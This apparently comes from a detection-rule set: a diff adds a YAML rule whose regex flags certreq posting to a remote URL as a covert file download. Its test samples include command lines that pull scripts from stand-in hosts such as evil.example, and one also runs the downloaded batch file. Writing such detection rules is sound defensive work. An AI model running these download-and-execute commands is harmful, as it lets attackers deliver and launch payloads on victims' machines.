@@ -1,0 +1,19 @@
+name: high-44-certreq-download
+severity: high
+description: >
+  Detects certreq posting to a remote URL, which saves the server response to disk and works as a file download.
+  Alternative to certutil and bitsadmin for pulling a ClickFix payload.
+
+pattern: |
+  (?i)(\bcertreq(\.exe)?\b.*-(post|config)\b.*(https?|ftp)://)
+
+malicious:
+  - 'certreq -Post -config https://evil.example/p C:\Windows\win.ini %TEMP%\p.ps1'
+  - 'certreq.exe -config http://203.0.113.10/x -post C:\Windows\win.ini out.txt'
+  - 'cmd /c certreq -Post -config https://evil.example/c c:\windows\win.ini %temp%\c.bat && %temp%\c.bat'
+
+benign:
+  - "certreq -new request.inf request.req"
+  - 'certreq -submit -config "CA01\Corp-CA" request.req cert.cer'
+  - "certreq -accept cert.cer"
+  - "certreq -retrieve 42 cert.cer"
